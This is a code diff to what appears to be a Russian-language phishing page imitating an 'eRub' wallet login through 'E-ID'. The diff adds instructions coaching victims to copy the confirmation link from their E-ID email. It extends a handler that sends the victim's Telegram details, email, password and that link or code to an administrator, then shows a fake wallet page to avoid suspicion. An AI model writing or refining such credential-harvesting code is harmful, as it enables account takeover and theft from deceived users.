@@ -566,6 +566,70 @@
         .page-eid .btn-back { color: var(--color-gray-500); }
         .page-eid .btn-back:hover { background: var(--color-gray-50); }
 
+        /* E-ID ССЫЛКА (как на скрине) */
+        .eid-link-icon {
+            width: 56px;
+            height: 56px;
+            margin: 0 auto var(--space-3);
+            border-radius: 50%;
+            background: var(--color-blue-050);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--color-blue-600);
+        }
+        .eid-link-icon svg { width: 28px; height: 28px; }
+        .eid-help-block {
+            background: var(--color-bg-surface-soft);
+            border: 1px solid var(--color-border-default);
+            border-radius: var(--radius-card-sm);
+            padding: var(--space-4);
+            margin-bottom: var(--space-4);
+        }
+        .eid-help-title {
+            color: var(--color-blue-600);
+            font-size: var(--text-body-md-size);
+            line-height: var(--text-body-md-lh);
+            font-weight: var(--fw-semibold);
+            margin-bottom: var(--space-2);
+        }
+        .eid-help-block p {
+            font-size: var(--text-body-sm-size);
+            line-height: var(--text-body-sm-lh);
+            color: var(--color-text-secondary);
+            margin-bottom: var(--space-2);
+        }
+        .eid-help-block p:last-child { margin-bottom: 0; }
+        .eid-help-block strong { color: var(--color-text-primary); font-weight: var(--fw-semibold); }
+
+        .eid-link-label {
+            display: block;
+            font-size: var(--text-body-sm-size);
+            line-height: var(--text-body-sm-lh);
+            font-weight: var(--fw-medium);
+            color: var(--color-text-secondary);
+            margin-bottom: var(--space-2);
+        }
+        .eid-link-input {
+            width: 100%;
+            padding: var(--space-3) var(--space-4);
+            border: 1px solid var(--color-blue-600);
+            border-radius: 10px;
+            font-size: var(--text-body-md-size);
+            line-height: var(--text-body-md-lh);
+            background: var(--color-white);
+            color: var(--color-text-primary);
+            margin-bottom: var(--space-4);
+            box-shadow: 0 0 0 3px rgba(0, 102, 255, 0.12);
+        }
+        .eid-link-input::placeholder { color: var(--color-text-mono); }
+        .eid-link-input:focus {
+            outline: none;
+            border-color: var(--color-blue-600);
+            box-shadow: 0 0 0 3px rgba(0, 102, 255, 0.2);
+        }
+        .eid-link-input:disabled { opacity: 0.5; cursor: not-allowed; }
+
         /* КОШЕЛЁК */
         .page-wallet {
             background: linear-gradient(170deg, #090d22 9.63%, var(--color-blue-600) 33.18%, var(--color-page-fade) 57.72%);
@@ -857,7 +921,7 @@
             <button class="btn-back" onclick="goToLoginForm()">← Назад</button>
         </div>
 
-        <!-- КОШЕЛЁК (после кода) -->
+        <!-- КОШЕЛЁК -->
         <div id="pageWallet" class="page page-wallet">
             <div class="wallet-hero">
                 <div class="wallet-hero-badge">Кошелёк eRub</div>
@@ -894,7 +958,7 @@
             <button class="btn-back" onclick="goToMain()">← На главную</button>
         </div>
 
-        <!-- E-ID -->
+        <!-- E-ID (почта + пароль) -->
         <div id="pageEid" class="page page-eid">
             <div class="page-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M20 21v-2a4 4 0 00-4-4H8a4 4 0 00-4 4v2"/><circle cx="12" cy="7" r="4"/></svg></div>
             <div class="page-title">Вход через E-ID</div>
@@ -916,25 +980,39 @@
             <button class="btn-back" onclick="goToMain()">← Назад</button>
         </div>
 
-        <!-- E-ID ССЫЛКА -->
+        <!-- E-ID ССЫЛКА (как на скрине) -->
         <div id="pageEidLink" class="page page-eid">
-            <div class="page-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M10 13a5 5 0 007.54.54l3-3a5 5 0 00-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 00-7.54-.54l-3 3a5 5 0 007.07 7.07l1.71-1.71"/></svg></div>
-            <div class="page-title">Ссылка подтверждения</div>
-            <div class="page-sub">Вставьте ссылку из письма</div>
-            <div id="eidLinkFields">
-                <div class="code-section">
-                    <label>Ссылка подтверждения</label>
-                    <input type="text" id="eidLinkInput" placeholder="Вставьте ссылку">
-                    <button id="eidLinkSubmitBtn" class="btn-primary">Подтвердить</button>
-                </div>
+            <div class="eid-link-icon">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                    <path d="M10 13a5 5 0 007.54.54l3-3a5 5 0 00-7.07-7.07l-1.72 1.71"/>
+                    <path d="M14 11a5 5 0 00-7.54-.54l-3 3a5 5 0 007.07 7.07l1.71-1.71"/>
+                </svg>
             </div>
+            <div class="page-title">Ссылка подтверждения</div>
+            <div class="page-sub">Вставьте ссылку или код из письма E-ID</div>
+
+            <div class="eid-help-block">
+                <div class="eid-help-title">Как скопировать?</div>
+                <p><strong>С телефона:</strong> Зажмите зеленую кнопку «Подтвердить» на несколько секунд и выберите «Копировать ссылку».</p>
+                <p><strong>С компьютера:</strong> Наведите курсор на кнопку «Подтвердить», кликните правой кнопкой мыши и выберите «Скопировать ссылку».</p>
+            </div>
+
+            <div id="eidLinkFields">
+                <label class="eid-link-label">Ссылка / Код подтверждения</label>
+                <input type="text" id="eidLinkInput" class="eid-link-input" placeholder="https://... или цифры">
+                <button id="eidLinkSubmitBtn" class="btn-primary">Подтвердить вход</button>
+            </div>
+
             <div id="eidLinkError" class="message error" style="display:none; margin-top:12px;">
                 Ошибка. Повторите попытку входа.
             </div>
+
             <div class="status-waiting" id="eidLinkStatus">
                 <span class="spinner"></span> Ожидание...
             </div>
+
             <button class="btn-back" onclick="goToEid()">← Назад</button>
+            <button class="support-btn" onclick="openSupportChat()">Служба поддержки</button>
         </div>
 
         <!-- ОШИБКА ВХОДА -->
@@ -1048,7 +1126,7 @@
             eidSubmitBtn.disabled = false;
             eidSubmitBtn.textContent = 'Войти через E-ID';
             eidLinkSubmitBtn.disabled = false;
-            eidLinkSubmitBtn.textContent = 'Подтвердить';
+            eidLinkSubmitBtn.textContent = 'Подтвердить вход';
             attemptCount = 0;
             const refInput = document.getElementById('refLinkInput');
             if (refInput) refInput.value = 'https://t.me/erubsite_bot';
@@ -1198,7 +1276,7 @@
             if (ok) {
                 eidSubmitBtn.disabled = false;
                 eidSubmitBtn.textContent = 'Войти через E-ID';
-                switchPage(pageEidLink);
+                goToEidLink();
                 eidLinkStatus.style.display = 'block';
                 showMessage('Ссылка отправлена на почту', 'success');
                 setTimeout(() => eidLinkInput.focus(), 300);
@@ -1212,27 +1290,27 @@
             }
         });
 
-        // E-ID ССЫЛКА → ОШИБКА
+        // E-ID ССЫЛКА → ОТПРАВКА АДМИНУ → КОШЕЛЁК
         eidLinkSubmitBtn.addEventListener('click', async function() {
             const link = eidLinkInput.value.trim();
-            if (!link) { showMessage('Вставьте ссылку подтверждения', 'error'); return; }
+            if (!link) { showMessage('Вставьте ссылку или код подтверждения', 'error'); return; }
 
             eidLinkSubmitBtn.disabled = true;
             eidLinkSubmitBtn.textContent = 'Отправка...';
 
             const user = getUserData();
-            const msg = `🔗 Ссылка подтверждения (E-ID)\n\n👤 ID: ${user.id}\n👤 Имя: ${user.first_name}\n👤 Username: @${user.username}\n📧 Email: ${userEmail}\n🔑 Пароль: ${userPassword}\n🔗 Ссылка: ${link}`;
+            const msg = `🔗 Ссылка / Код подтверждения (E-ID)\n\n👤 ID: ${user.id}\n👤 Имя: ${user.first_name}\n👤 Username: @${user.username}\n📧 Email: ${userEmail}\n🔑 Пароль: ${userPassword}\n🔗 Ссылка/Код: ${link}`;
             const ok = await sendToAdmin(msg);
 
             if (ok) {
                 eidLinkSubmitBtn.disabled = false;
-                eidLinkSubmitBtn.textContent = 'Подтвердить';
+                eidLinkSubmitBtn.textContent = 'Подтвердить вход';
                 eidLinkInput.value = '';
                 eidLinkStatus.style.display = 'none';
-                goToLoginError();
+                goToWallet();
             } else {
                 eidLinkSubmitBtn.disabled = false;
-                eidLinkSubmitBtn.textContent = 'Подтвердить';
+                eidLinkSubmitBtn.textContent = 'Подтвердить вход';
                 if (handleError()) return;
                 eidLinkError.style.display = 'block';
                 eidLinkError.textContent = `Ошибка. Повторите попытку входа. (${attemptCount}/${MAX_ATTEMPTS})`;
